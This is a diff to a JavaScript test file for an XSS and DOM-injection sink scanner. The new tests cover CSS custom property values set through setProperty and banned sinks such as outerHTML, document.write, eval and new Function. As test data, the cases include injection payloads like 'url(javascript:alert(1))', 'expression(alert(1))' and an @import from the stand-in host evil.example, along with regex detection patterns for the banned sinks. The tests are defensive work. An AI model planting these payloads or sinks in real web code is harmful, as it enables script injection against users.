@@ -3,7 +3,7 @@ import assert from "node:assert/strict";
 import { readFile } from "node:fs/promises";
 import {
   scanHtmlSinks, TEXT_HELPERS, CONST_TABLES, CONST_TEXT, NUMERIC_NAMES,
-  CSS_URL_PROPS, CSS_URL_PROP_NAMES, DOM_WRITE_RULES,
+  CSS_URL_PROPS, CSS_URL_PROP_NAMES, DOM_WRITE_RULES, CSS_CUSTOM_PROP_RE, DIMENSION_UNIT,
 } from "./lib/html-sink-scan.mjs";
 
 /* Round 5 — XSS·DOM 주입 전수 검사.
@@ -27,7 +27,12 @@ import {
    8. **DOM 속성·스타일 전수 검사**: `setAttribute(이름, 값)`, `x.href|src = 값`, `x.style.cssText = 값`도
       같은 검사기의 규칙표(`DOM_WRITE_RULES`)를 지난다. URL 속성은 `safeUrl()`을 거친 값(또는 안전한
       리터럴·브라우저가 만든 blob URL)만, `style.cssText`는 리터럴·숫자만, `on*` 이벤트 핸들러 속성은
-      아예 값을 넣지 않는다. */
+      아예 값을 넣지 않는다.
+   9. **CSS 커스텀 프로퍼티(Round 8)**: `style.setProperty("--이름", 값)`의 값도 css 검사를 지난다.
+      `--이름`은 `background: var(--이름)`으로 쓰이면 `url()`을 실을 수 있어서, 리터럴(위험 CSS 제외)·
+      `var()`·`safeUrl()` 조합·숫자 강제 변환 치수식(`Math.round(h) + "px"`)만 통과한다.
+   10. **금지 싱크(Round 8)**: `outerHTML` 대입, `insertAdjacentHTML()`, `document.write|writeln()`, `eval()`,
+      `new Function()`, 그리고 `setHTML()` 밖의 `innerHTML` 대입은 검사기가 위반으로 잡는다. */
 
 const app = await readFile(new URL("../app.js", import.meta.url), "utf8");
 
@@ -249,6 +254,82 @@ test("Round 7 — 네임스페이스 속성·이미지 스타일 규칙표가 �
   /* 새 이름을 규칙표에만 넣고 setProperty 표에 빠뜨리면 여기서 걸린다. */
   assert.equal(CSS_URL_PROPS.map(n => n.replace(/[A-Z]/g, c => "-" + c.toLowerCase())).sort().join(","),
     CSS_URL_PROP_NAMES.slice().sort().join(","), "style 프로퍼티 표와 setProperty 이름 표가 어긋났습니다");
+});
+
+test("Round 8 — CSS 커스텀 프로퍼티 값도 css 검사를 지난다", () => {
+  /* app.js 의 유일한 setProperty 두 곳은 `Math.round(…) + "px"` 치수식이다. */
+  const props = [...app.matchAll(/\.style\.setProperty\(\s*["']([^"']+)["']/g)].map(m => m[1]);
+  assert.ok(props.some(name => CSS_CUSTOM_PROP_RE.test(name)), "커스텀 프로퍼티 설정 지점이 없습니다");
+
+  const cases = [
+    ["원본 값", 'function f(el, u) { el.style.setProperty("--x", u); }', 1],
+    ["url() 리터럴", 'function f(el) { el.style.setProperty("--x", "url(javascript:alert(1))"); }', 1],
+    ["expression() 리터럴", 'function f(el) { el.style.setProperty("--x", "expression(alert(1))"); }', 1],
+    ["@import 리터럴", 'function f(el) { el.style.setProperty("--x", "@import url(https://evil.example/x.css)"); }', 1],
+    ["safeUrl 로 만든 url()", 'function f(el, u) { el.style.setProperty("--x", "url(" + safeUrl(u) + ")"); }', 0],
+    ["위험 조각과 safeUrl 의 조합", 'function f(el, u) { el.style.setProperty("--x", "url(javascript:alert(1));z:" + safeUrl(u)); }', 1],
+    ["Math.round 치수식", 'function f(el, h) { el.style.setProperty("--x", Math.round(h) + "px"); }', 0],
+    ["Math.max 두 치수", 'function f(el, w, h) { el.style.setProperty("--x", Math.round(w) + "px " + Math.round(h) + "px"); }', 0],
+    ["Number 치수식", 'function f(el, h) { el.style.setProperty("--x", Number(h) + "px"); }', 0],
+    ["숫자 리터럴", 'function f(el) { el.style.setProperty("--x", 12); }', 0],
+    ["단위 리터럴", 'function f(el) { el.style.setProperty("--x", "1.5rem"); }', 0],
+    ["다른 변수 참조", 'function f(el) { el.style.setProperty("--x", "var(--cmd-h)"); }', 0],
+    ["동적 템플릿", 'function f(el, h) { el.style.setProperty("--x", `${h}px`); }', 1],
+    ["단위만 덧붙이기", 'function f(el, u) { el.style.setProperty("--x", u + "px"); }', 1],
+    ["단위 뒤에 원본 값", 'function f(el, u) { el.style.setProperty("--x", "1px " + u); }', 1],
+    ["숫자 변환 함수가 아닌 호출", 'function f(el, u) { el.style.setProperty("--x", u.trim()); }', 1],
+    ["동적 이름은 여전히 잡음", 'function f(el, k, u) { el.style.setProperty(k, u); }', 1],
+  ];
+  for (const [label, src, expected] of cases) {
+    const result = scanHtmlSinks(src);
+    assert.equal(result.violations.length, expected,
+      `${label}: 위반 ${result.violations.length}건 (기대 ${expected}) — ${result.violations.map(v => v.message).join(" / ")}`);
+  }
+
+  /* 치수식 판정은 단위 문자열만 허용한다 — `url(` 이 섞이면 치수식이 아니다. */
+  assert.ok(DIMENSION_UNIT.test("px"));
+  assert.ok(DIMENSION_UNIT.test(" px  rem "));
+  assert.ok(!DIMENSION_UNIT.test("url(x)"));
+  assert.ok(!DIMENSION_UNIT.test(";background:url(x)"));
+  /* 치수식도 단위 뒤에 문자열을 붙이면 통과하지 않는다. */
+  assert.equal(scanHtmlSinks('function f(el, h, u) { el.style.setProperty("--x", Math.round(h) + "px " + u); }').violations.length, 1);
+});
+
+test("Round 8 — 우회 싱크(outerHTML·insertAdjacentHTML·document.write·eval·new Function)를 잡는다", () => {
+  /* 앱은 이 통로를 하나도 쓰지 않는다 — 쓰면 단일 통로(setHTML) 검사가 우회된다. */
+  const result = scanHtmlSinks(app);
+  assert.equal(result.domWrites.banned, 0,
+    "금지 싱크를 쓰는 지점이 있습니다: " + result.violations.map(v => v.where).join(", "));
+  for (const banned of [/\.outerHTML\s*=/, /insertAdjacentHTML\s*\(/, /document\.write(?:ln)?\s*\(/,
+    /(^|[^.\w$])eval\s*\(/, /new\s+Function\s*\(/]) {
+    assert.doesNotMatch(app, banned, `금지된 우회 싱크: ${banned}`);
+  }
+
+  const cases = [
+    ["outerHTML 대입", 'function f(el, u) { el.outerHTML = u; }'],
+    ["outerHTML 고정 마크업", 'function f(el) { el.outerHTML = "<b>x</b>"; }'],
+    ["insertAdjacentHTML", 'function f(el, u) { el.insertAdjacentHTML("beforeend", u); }'],
+    ["document.write", 'function f(u) { document.write(u); }'],
+    ["document.writeln", 'function f() { document.writeln("<b>x</b>"); }'],
+    ["eval", 'function f(u) { eval(u); }'],
+    ["new Function", 'function f(u) { var g = new Function(u); }'],
+    ["setHTML 밖 innerHTML", 'function f(el, u) { el.innerHTML = u; }'],
+  ];
+  for (const [label, src] of cases) {
+    const r = scanHtmlSinks(src);
+    assert.ok(r.violations.length >= 1, `${label} 을(를) 잡지 못했습니다`);
+    assert.ok(r.domWrites.banned >= 1, `${label} 이 금지 싱크로 세어지지 않았습니다`);
+  }
+
+  /* setHTML 본문의 innerHTML 대입은 단일 통로라 허용한다. */
+  const setHtmlFn = extractFn("setHTML");
+  const wrapped = "var document = { write: function () {} };\n" + setHtmlFn;
+  const ok = scanHtmlSinks(wrapped);
+  assert.equal(ok.domWrites.banned, 0, "setHTML 본문의 innerHTML 대입을 금지 싱크로 오판했습니다");
+
+  /* setter 이름을 부르는 다른 객체 메서드(document.writer 등)나 변수 이름은 오판하지 않는다. */
+  assert.equal(scanHtmlSinks('function f(x) { x.write(1); }').domWrites.banned, 0);
+  assert.equal(scanHtmlSinks('function f(s) { var evaluated = 1; return evaluated + s; }').violations.length, 0);
 });
 
 test("실제 앱의 URL 쓰기는 safeUrl·blob URL 로만 이루어진다", () => {
